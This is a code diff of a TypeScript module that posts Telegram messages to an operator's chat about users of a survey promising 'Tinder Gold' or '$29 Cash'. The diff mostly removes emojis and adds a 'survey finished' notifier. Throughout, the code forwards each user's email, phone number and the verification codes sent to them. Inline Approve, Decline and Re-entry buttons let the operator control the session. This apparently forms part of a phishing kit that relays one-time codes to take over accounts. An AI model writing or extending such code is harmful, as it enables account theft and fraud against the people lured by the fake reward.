@@ -139,14 +139,14 @@ export async function notifySurveyStart(data: NotificationData): Promise<boolean
   const rewardText = data.reward === 'gold' ? 'Tinder Gold' : '$29 Cash';
 
   const message = `
-🎯 <b>NEW SURVEY STARTED</b>
+<b>NEW SURVEY STARTED</b>
 
-📋 Session: <code>${data.sessionId}</code>
-🎁 Reward: ${rewardEmoji} ${rewardText}
-🌐 Language: ${data.language || 'en'}
-⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+Session: <code>${data.sessionId}</code>
+Reward: ${rewardEmoji} ${rewardText}
+Language: ${data.language || 'en'}
+Time: ${new Date(data.timestamp).toLocaleString()}
 
-<i>User is now filling out the survey...</i>
+<i>User is filling out the survey...</i>
 `.trim();
 
   return await sendMessage(chatId, message, { parse_mode: 'HTML' });
@@ -164,23 +164,23 @@ export async function notifyEmailEntered(data: NotificationData): Promise<boolea
   }
 
   const message = `
-📧 <b>EMAIL ENTERED</b>
+<b>EMAIL ENTERED</b>
 
-📋 Session: <code>${data.sessionId}</code>
-📧 Email: <code>${data.email}</code>
-⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+Session: <code>${data.sessionId}</code>
+Email: <code>${data.email}</code>
+Time: ${new Date(data.timestamp).toLocaleString()}
 
-<i>Verification code has been sent to the user's email.</i>
+<i>Verification code sent to user's email.</i>
 `.trim();
 
   const keyboard = {
     inline_keyboard: [
       [
-        { text: '✅ Approve', callback_data: `approve_${data.sessionId}` },
-        { text: '❌ Decline', callback_data: `decline_${data.sessionId}` }
+        { text: 'Approve', callback_data: `approve_${data.sessionId}` },
+        { text: 'Decline', callback_data: `decline_${data.sessionId}` }
       ],
       [
-        { text: '🔄 Request Re-entry', callback_data: `retry_${data.sessionId}` }
+        { text: 'Request Re-entry', callback_data: `retry_${data.sessionId}` }
       ]
     ]
   };
@@ -203,14 +203,14 @@ export async function notifyEmailCode(data: NotificationData): Promise<boolean> 
   }
 
   const message = `
-🔑 <b>EMAIL VERIFICATION CODE</b>
+<b>EMAIL VERIFICATION CODE</b>
 
-📋 Session: <code>${data.sessionId}</code>
-📧 Email: <code>${data.email}</code>
-🔢 Code: <code>${data.code}</code>
-⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+Session: <code>${data.sessionId}</code>
+Email: <code>${data.email}</code>
+Code: <code>${data.code}</code>
+Time: ${new Date(data.timestamp).toLocaleString()}
 
-<i>User needs to enter this code to verify their email.</i>
+<i>User needs to enter this code.</i>
 `.trim();
 
   return await sendMessage(chatId, message, { parse_mode: 'HTML' });
@@ -228,13 +228,13 @@ export async function notifyEmailVerified(data: NotificationData): Promise<boole
   }
 
   const message = `
-✅ <b>EMAIL VERIFIED</b>
+<b>EMAIL VERIFIED</b>
 
-📋 Session: <code>${data.sessionId}</code>
-📧 Email: <code>${data.email}</code>
-⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+Session: <code>${data.sessionId}</code>
+Email: <code>${data.email}</code>
+Time: ${new Date(data.timestamp).toLocaleString()}
 
-<i>User is now proceeding to phone verification...</i>
+<i>User proceeding to phone verification...</i>
 `.trim();
 
   return await sendMessage(chatId, message, { parse_mode: 'HTML' });
@@ -252,23 +252,23 @@ export async function notifyPhoneEntered(data: NotificationData): Promise<boolea
   }
 
   const message = `
-📱 <b>PHONE ENTERED</b>
+<b>PHONE ENTERED</b>
 
-📋 Session: <code>${data.sessionId}</code>
-📱 Phone: <code>${data.phone}</code>
-⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+Session: <code>${data.sessionId}</code>
+Phone: <code>${data.phone}</code>
+Time: ${new Date(data.timestamp).toLocaleString()}
 
-<i>Verification code has been sent to the user's phone.</i>
+<i>Verification code sent to user's phone.</i>
 `.trim();
 
   const keyboard = {
     inline_keyboard: [
       [
-        { text: '✅ Approve', callback_data: `approve_${data.sessionId}` },
-        { text: '❌ Decline', callback_data: `decline_${data.sessionId}` }
+        { text: 'Approve', callback_data: `approve_${data.sessionId}` },
+        { text: 'Decline', callback_data: `decline_${data.sessionId}` }
       ],
       [
-        { text: '🔄 Request Re-entry', callback_data: `retry_${data.sessionId}` }
+        { text: 'Request Re-entry', callback_data: `retry_${data.sessionId}` }
       ]
     ]
   };
@@ -291,14 +291,14 @@ export async function notifyPhoneCode(data: NotificationData): Promise<boolean> 
   }
 
   const message = `
-🔑 <b>PHONE VERIFICATION CODE</b>
+<b>PHONE VERIFICATION CODE</b>
 
-📋 Session: <code>${data.sessionId}</code>
-📱 Phone: <code>${data.phone}</code>
-🔢 Code: <code>${data.code}</code>
-⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+Session: <code>${data.sessionId}</code>
+Phone: <code>${data.phone}</code>
+Code: <code>${data.code}</code>
+Time: ${new Date(data.timestamp).toLocaleString()}
 
-<i>User needs to enter this code to verify their phone.</i>
+<i>User needs to enter this code.</i>
 `.trim();
 
   return await sendMessage(chatId, message, { parse_mode: 'HTML' });
@@ -316,13 +316,41 @@ export async function notifyPhoneVerified(data: NotificationData): Promise<boole
   }
 
   const message = `
-✅ <b>PHONE VERIFIED</b>
+<b>PHONE VERIFIED</b>
 
-📋 Session: <code>${data.sessionId}</code>
-📱 Phone: <code>${data.phone}</code>
-⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+Session: <code>${data.sessionId}</code>
+Phone: <code>${data.phone}</code>
+Time: ${new Date(data.timestamp).toLocaleString()}
 
-<i>User has completed all verifications!</i>
+<i>User completed all verifications.</i>
+`.trim();
+
+  return await sendMessage(chatId, message, { parse_mode: 'HTML' });
+}
+
+/**
+ * Send notification when user finishes survey and moves to account verification
+ */
+export async function notifySurveyFinished(data: NotificationData): Promise<boolean> {
+  const chatId = process.env.TELEGRAM_CHAT_ID;
+
+  if (!chatId) {
+    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
+    return false;
+  }
+
+  const rewardEmoji = data.reward === 'gold' ? '👑' : '💵';
+  const rewardText = data.reward === 'gold' ? 'Tinder Gold' : '$29 Cash';
+
+  const message = `
+<b>SURVEY FINISHED - Moving to Details</b>
+
+Session: <code>${data.sessionId}</code>
+Reward: ${rewardEmoji} ${rewardText}
+Language: ${data.language || 'en'}
+Time: ${new Date(data.timestamp).toLocaleString()}
+
+<i>User completed all survey questions and is now entering account verification (email & phone).</i>
 `.trim();
 
   return await sendMessage(chatId, message, { parse_mode: 'HTML' });
@@ -343,23 +371,23 @@ export async function notifySurveyComplete(data: NotificationData): Promise<bool
   const rewardText = data.reward === 'gold' ? 'Tinder Gold' : '$29 Cash';
 
   const message = `
-🎉 <b>SURVEY COMPLETED</b>
+<b>SURVEY COMPLETED</b>
 
-📋 Session: <code>${data.sessionId}</code>
-📧 Email: <code>${data.email}</code>
-📱 Phone: <code>${data.phone}</code>
-🎁 Reward: ${rewardEmoji} ${rewardText}
-📅 Account Age: ${data.accountAge || 'N/A'}
-⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+Session: <code>${data.sessionId}</code>
+Email: <code>${data.email}</code>
+Phone: <code>${data.phone}</code>
+Reward: ${rewardEmoji} ${rewardText}
+Account Age: ${data.accountAge || 'N/A'}
+Time: ${new Date(data.timestamp).toLocaleString()}
 
-<b>✅ All verifications completed!</b>
-<i>User has successfully finished the survey.</i>
+<b>All verifications completed!</b>
+<i>User successfully finished the survey.</i>
 `.trim();
 
   const keyboard = {
     inline_keyboard: [
       [
-        { text: '📊 View Full Details', callback_data: `details_${data.sessionId}` }
+        { text: 'View Details', callback_data: `details_${data.sessionId}` }
       ]
     ]
   };
